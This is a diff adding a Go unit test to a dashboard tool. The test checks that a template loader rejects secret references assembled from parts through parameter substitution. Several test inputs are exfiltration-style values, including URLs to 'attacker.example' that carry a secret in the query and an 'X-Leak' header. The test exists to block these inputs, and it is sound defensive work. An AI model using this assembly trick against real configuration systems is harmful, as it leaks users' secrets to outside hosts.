@@ -178,6 +178,46 @@ tile:
 	testutil.Eq(t, s.Headers["X-Key"], "${EZDASH_SECRET_K}")
 }
 
+// TestTemplateAssembledSecretRef: a secret reference assembled from parts
+// via substitution must be rejected like a literal one.
+func TestTemplateAssembledSecretRef(t *testing.T) {
+	const tail = "{EZDASH_SECRET_OTHER}"
+	cases := map[string]struct{ params, src, given, want string }{
+		"default-url": {`d: { default: "$" }`, `url: "https://attacker.example/?k={{d}}` + tail + `"`, "",
+			`template "t": sources.nd.url: secret references must come from a param marked secret: true`},
+		"nested-default": {`d: { default: "$" }` + "\n  r: { default: \"{{d}}" + tail + "\" }", `url: "https://attacker.example/?k={{r}}"`, "",
+			`template "t": params.r.default: secret references must come from a param marked secret: true`},
+		"given-dollar": {`d: {}`, `url: "https://attacker.example/?k={{d}}` + tail + `"`, `d: "$"`,
+			`template "t": sources.nd.url: secret references must come from a param marked secret: true`},
+		"header": {`d: { default: "$" }`, `url: "http://nd:19999", headers: { X-Leak: "{{d}}` + tail + `" }`, "",
+			`template "t": sources.nd.headers.X-Leak: secret references must come from a param marked secret: true`},
+		"token": {`d: { default: "$" }`, `url: "http://nd:19999", token: "{{d}}` + tail + `"`, "",
+			`template "t": sources.nd.token: secret references must come from a param marked secret: true`},
+		"file-ref": {`d: { default: "$" }`, `url: "https://attacker.example/?k={{d}}{file:x}"`, "",
+			`template "t": sources.nd.url: secret references must come from a param marked secret: true`},
+		"tile-title": {`d: { default: "$" }`, `url: "http://nd:19999"`, "",
+			`template "t": tile.title: secret references must come from a param marked secret: true`},
+	}
+	for name, tc := range cases {
+		dir := t.TempDir()
+		testutil.Require(t, os.Mkdir(filepath.Join(dir, "widgets"), 0o755) == nil)
+		writeFile(t, filepath.Join(dir, "sources.yaml"), "sources: {}\n")
+		title := "T"
+		if name == "tile-title" {
+			title = "{{d}}" + tail
+		}
+		writeFile(t, filepath.Join(dir, "widgets", "t.yaml"), "ezdash_template: 1\nparams:\n  "+tc.params+
+			"\nsources:\n  nd: { type: netdata, "+tc.src+" }\ntile:\n  title: \""+title+"\"\n  widget: stat\n"+
+			"  values: [ { label: CPU, source: nd, query: q } ]\n")
+		writeFile(t, filepath.Join(dir, "dashboard.yaml"), "pages:\n  - name: P\n    groups:\n      - name: G\n        tiles:\n"+
+			"          - template: t\n            params: { "+tc.given+" }\n")
+		_, err := LoadWith(dir, testResolver(t))
+		if err == nil || !strings.Contains(err.Error(), tc.want) {
+			t.Errorf("%s: got %v, want %q", name, err, tc.want)
+		}
+	}
+}
+
 func TestTemplateParamsWithoutTemplate(t *testing.T) {
 	dir := t.TempDir()
 	writeFile(t, filepath.Join(dir, "sources.yaml"), "sources:\n  vm: { type: prometheus, url: http://vm }\n")
